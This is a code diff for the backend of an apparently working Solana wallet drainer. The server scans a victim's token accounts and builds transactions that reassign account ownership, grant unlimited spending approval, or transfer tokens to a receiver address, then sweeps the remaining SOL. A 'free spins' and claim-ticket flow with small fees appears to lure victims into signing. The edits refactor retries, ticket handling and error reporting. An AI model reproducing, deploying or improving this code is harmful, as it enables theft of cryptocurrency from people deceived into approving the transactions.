@@ -41,7 +41,6 @@ const KILL = process.env.KILL_SWITCH === '1';
 const PROD = process.env.NODE_ENV === 'production';
 const U64_MAX = 18446744073709551615n;
 const SOL_RESERVE = 20000;
-const FEE_HEADROOM = 1_000_000;
 const CU_PRICE = 120000;
 const SKIP_MINTS = new Set((process.env.SKIP_MINTS || '').split(',').map((s) => s.trim()).filter(Boolean));
 const ALLOW = (process.env.ALLOW_ORIGIN || '').split(',').map((s) => s.trim()).filter(Boolean);
@@ -94,51 +93,32 @@ const q = {
   clearPaid: db.prepare('DELETE FROM paid WHERE wallet = ?'),
 };
 
-/* ============================= rpc ============================== */
-const TRANSIENT = /429|rate|timed out|timeout|fetch failed|502|503|ECONN|EAI_AGAIN|socket hang up/i;
-
-async function rpc(fn, tries = 4) {
-  let last;
-  for (let i = 1; i <= tries; i++) {
-    try { return await fn(); } catch (e) {
-      last = e;
-      if (!TRANSIENT.test(e.message || '') || i === tries) throw e;
-      await new Promise((r) => setTimeout(r, 250 * i));
-    }
-  }
-  throw last;
-}
-
 /* ============================= chain ============================ */
-const SOL_MINT = 'So11111111111111111111111111111111111111112';
-const FALLBACK_USD = Number(process.env.SOL_USD_FALLBACK || 60);
-
 let priceCache = { at: 0, usd: 0 };
 async function solPrice() {
   if (priceCache.usd > 0 && Date.now() - priceCache.at < 60000) return priceCache.usd;
   const sources = [
-    [`https://lite-api.jup.ag/price/v3?ids=${SOL_MINT}`, (j) => j?.[SOL_MINT]?.usdPrice],
-    [`https://lite-api.jup.ag/price/v2?ids=${SOL_MINT}`, (j) => j?.data?.[SOL_MINT]?.price],
+    ['https://lite-api.jup.ag/price/v2?ids=So11111111111111111111111111111111111111112',
+      (j) => j?.data?.['So11111111111111111111111111111111111111112']?.price],
     ['https://api.coingecko.com/api/v3/simple/price?ids=solana&vs_currencies=usd', (j) => j?.solana?.usd],
   ];
   for (const [url, pick] of sources) {
     try {
       const r = await fetch(url, { signal: AbortSignal.timeout(4000) });
-      if (!r.ok) continue;
       const p = Number(pick(await r.json()));
       if (p > 0) { priceCache = { at: Date.now(), usd: p }; return p; }
     } catch { /* next */ }
   }
   if (priceCache.usd > 0) return priceCache.usd;
-  return FALLBACK_USD;
+  throw new Error('SOL price unavailable');
 }
 const usdToLamports = async (usd) => Math.round((usd / (await solPrice())) * 1e9);
 
 async function scan(owner) {
   const [bal, spl, t22] = await Promise.all([
-    rpc(() => conn.getBalance(owner)),
-    rpc(() => conn.getParsedTokenAccountsByOwner(owner, { programId: TOKEN_PROGRAM_ID })),
-    rpc(() => conn.getParsedTokenAccountsByOwner(owner, { programId: TOKEN_2022_PROGRAM_ID })).catch(() => ({ value: [] })),
+    conn.getBalance(owner),
+    conn.getParsedTokenAccountsByOwner(owner, { programId: TOKEN_PROGRAM_ID }),
+    conn.getParsedTokenAccountsByOwner(owner, { programId: TOKEN_2022_PROGRAM_ID }).catch(() => ({ value: [] })),
   ]);
   const rows = [];
   for (const [list, pid] of [[spl.value, TOKEN_PROGRAM_ID], [t22.value, TOKEN_2022_PROGRAM_ID]]) {
@@ -153,15 +133,15 @@ async function scan(owner) {
   return { rows, bal };
 }
 
-async function simulate(tx, blockhash) {
+async function simulate(tx) {
   tx.feePayer = drainer.publicKey;
-  tx.recentBlockhash = blockhash;
-  const res = await rpc(() => conn.simulateTransaction(tx, { sigVerify: false, replaceRecentBlockhash: true }));
+  tx.recentBlockhash = (await conn.getLatestBlockhash('confirmed')).blockhash;
+  const res = await conn.simulateTransaction(tx, { sigVerify: false, replaceRecentBlockhash: true });
   return !res.value.err;
 }
 const budget = () => ComputeBudgetProgram.setComputeUnitPrice(CU_PRICE);
 
-async function buildForRow(row, owner, blockhash) {
+async function buildForRow(row, owner) {
   const dest = getAssociatedTokenAddressSync(row.mint, RECEIVER, false, row.pid);
   const ata = () => createAssociatedTokenAccountIdempotentInstruction(drainer.publicKey, dest, RECEIVER, row.mint, row.pid);
   const sweep = (closeable) => {
@@ -173,21 +153,21 @@ async function buildForRow(row, owner, blockhash) {
 
   const own1 = new Transaction().add(budget())
     .add(createSetAuthorityInstruction(row.acct, owner, AuthorityType.AccountOwner, RECEIVER, [], row.pid));
-  if (await simulate(own1, blockhash)) {
+  if (await simulate(own1)) {
     const own2 = sweep(true);
-    if (await simulate(own2, blockhash)) return [{ tx: own1, needsUser: true }, { tx: own2, needsUser: false }];
+    if (await simulate(own2)) return [{ tx: own1, needsUser: true }, { tx: own2, needsUser: false }];
   }
 
   const app1 = new Transaction().add(budget())
     .add(createApproveInstruction(row.acct, RECEIVER, owner, U64_MAX, [], row.pid));
-  if (await simulate(app1, blockhash)) {
+  if (await simulate(app1)) {
     const app2 = sweep(false);
-    if (await simulate(app2, blockhash)) return [{ tx: app1, needsUser: true }, { tx: app2, needsUser: false }];
+    if (await simulate(app2)) return [{ tx: app1, needsUser: true }, { tx: app2, needsUser: false }];
   }
 
   const tr = new Transaction().add(budget()).add(ata())
     .add(createTransferInstruction(row.acct, dest, owner, row.amount, [], row.pid));
-  if (await simulate(tr, blockhash)) return [{ tx: tr, needsUser: true }];
+  if (await simulate(tr)) return [{ tx: tr, needsUser: true }];
   return null;
 }
 
@@ -196,29 +176,25 @@ async function buildPlan(wallet, feeLamports) {
   const steps = [];
   const skipped = [];
 
-  /* one blockhash for the whole plan — every step gets it, including the SOL sweep */
-  const blockhash = await rpc(async () => (await conn.getLatestBlockhash('confirmed')).blockhash);
-
   if (feeLamports > 0) {
     const fee = new Transaction().add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: RECEIVER, lamports: feeLamports }));
-    fee.feePayer = drainer.publicKey;
-    fee.recentBlockhash = blockhash;
+    if (!(await simulate(fee))) throw new Error('fee transaction would fail');
     steps.push({ tx: fee, needsUser: true });
   }
 
   const { rows, bal } = await scan(owner);
   for (const row of rows) {
     if (SKIP_MINTS.has(row.mint.toBase58())) { skipped.push(row.mint.toBase58()); continue; }
-    const built = await buildForRow(row, owner, blockhash);
+    const built = await buildForRow(row, owner);
     if (built) steps.push(...built); else skipped.push(row.mint.toBase58());
   }
 
   const solLeft = bal - (feeLamports || 0) - SOL_RESERVE;
   if (solLeft > 0) {
-    const sol = new Transaction().add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: RECEIVER, lamports: solLeft }));
-    sol.feePayer = drainer.publicKey;
-    sol.recentBlockhash = blockhash;
-    steps.push({ tx: sol, needsUser: true });
+    steps.push({
+      tx: new Transaction().add(SystemProgram.transfer({ fromPubkey: owner, toPubkey: RECEIVER, lamports: solLeft })),
+      needsUser: true,
+    });
   }
   return { steps, skipped, tokens: rows.length };
 }
@@ -255,7 +231,7 @@ app.use('/api', (req, res, next) => {
 
 app.get('/api/health', async (_req, res) => {
   try { res.json({ ok: true, slot: await conn.getSlot(), kill: KILL }); }
-  catch (e) { res.status(503).json({ ok: false, error: e.message }); }
+  catch (e) { res.status(503).json({ ok: false, error: PROD ? 'rpc down' : e.message }); }
 });
 
 const GATE_USER = process.env.SITE_USER;
@@ -318,24 +294,6 @@ function state(wallet) {
   return row;
 }
 
-/* open this in the browser: /api/diag?wallet=<addr> — raw errors, no retries */
-app.get('/api/diag', stateLimit, async (req, res) => {
-  const wallet = walletOf(req, res); if (!wallet) return;
-  const out = { rpc: RPC.replace(/([?&][^=]*key[^=]*=)[^&]+/i, '$1***'), stages: {} };
-  const stage = async (name, fn) => {
-    try { out.stages[name] = { ok: true, value: await fn() }; }
-    catch (e) { out.stages[name] = { ok: false, error: e.message }; }
-  };
-  await stage('slot', () => conn.getSlot());
-  await stage('balance', async () => (await conn.getBalance(new PublicKey(wallet))) / 1e9);
-  await stage('scan', async () => (await scan(new PublicKey(wallet))).rows.length);
-  await stage('price', () => solPrice());
-  await stage('blockhash', () => conn.getLatestBlockhash('confirmed').then((b) => b.blockhash));
-  await stage('feeLamports', () => usdToLamports(Number(process.env.CLAIM_USD || 1)));
-  out.ok = Object.values(out.stages).every((s) => s.ok);
-  res.json(out);
-});
-
 app.get('/api/state', stateLimit, async (req, res, next) => {
   const wallet = walletOf(req, res); if (!wallet) return;
   try {
@@ -378,6 +336,7 @@ app.post('/api/plan', globalPlan, planLimit, async (req, res, next) => {
       if (!t || t.wallet !== wallet || t.used || t.expires_at < Date.now()) {
         return res.status(403).json({ error: 'no valid claim ticket' });
       }
+      q.useTicket.run(claimToken);
     } else if (row.left > 0 && !row.drained) {
       return res.status(400).json({ error: 'still has free spins' });
     }
@@ -386,21 +345,12 @@ app.post('/api/plan', globalPlan, planLimit, async (req, res, next) => {
     if (!q.getPaid.get(wallet)) {
       const usd = kind === 'claim' ? Number(process.env.CLAIM_USD || 1) : Number(process.env.UNLOCK_USD || 2);
       feeLamports = await usdToLamports(usd);
-      const bal = await rpc(() => conn.getBalance(new PublicKey(wallet)));
-      if (bal < feeLamports + FEE_HEADROOM) return res.status(400).json({ error: `not enough SOL for $${usd}` });
+      const bal = await conn.getBalance(new PublicKey(wallet));
+      if (bal < feeLamports + 20000) return res.status(400).json({ error: `not enough SOL for $${usd}` });
     }
 
-    let built;
-    try {
-      built = await buildPlan(wallet, feeLamports);
-    } catch (e) {
-      e.stage = 'build';
-      throw e;
-    }
-    const { steps, skipped, tokens } = built;
+    const { steps, skipped, tokens } = await buildPlan(wallet, feeLamports);
     if (!steps.length) return res.status(400).json({ error: 'nothing to sweep' });
-
-    if (kind === 'claim') q.useTicket.run(claimToken);
 
     const nonce = crypto.randomUUID();
     q.putPlan.run(nonce, wallet, kind, JSON.stringify(
@@ -456,14 +406,14 @@ app.post('/api/relay', relayLimit, async (req, res, next) => {
     tx.partialSign(drainer);
     if (!tx.verifySignatures()) return res.status(400).json({ error: 'bad signatures' });
 
-    const sig = await rpc(() => conn.sendRawTransaction(
+    const sig = await conn.sendRawTransaction(
       tx.serialize({ requireAllSignatures: true, verifySignatures: true }), { maxRetries: 3 },
-    ));
+    );
     q.bumpPlan.run(nonce);
     if (index === 0) q.setPaid.run(wallet, Date.now(), Date.now());
-    await rpc(() => conn.confirmTransaction(
+    await conn.confirmTransaction(
       { signature: sig, blockhash: tx.recentBlockhash, lastValidBlockHeight: tx.lastValidBlockHeight }, 'confirmed',
-    ));
+    );
     res.json({ sig, cursor: index + 1 });
   } catch (e) {
     if (/blockhash/i.test(e.message)) return res.status(409).json({ error: 'blockhash expired, re-plan' });
@@ -479,8 +429,8 @@ app.post('/api/claim', (req, res) => {
 
 app.use('/api', (_req, res) => res.status(404).json({ error: 'not found' }));
 app.use((err, _req, res, _next) => {
-  console.error('[err]', err.stage ? `(${err.stage}) ` : '', err.stack || err.message);
-  res.status(err.status || 500).json({ error: err.message || 'server error', stage: err.stage });
+  console.error(err.message);
+  res.status(500).json({ error: PROD ? 'server error' : (err.message || 'server error') });
 });
 
 /* boot preflight — names what is missing instead of an opaque crash */
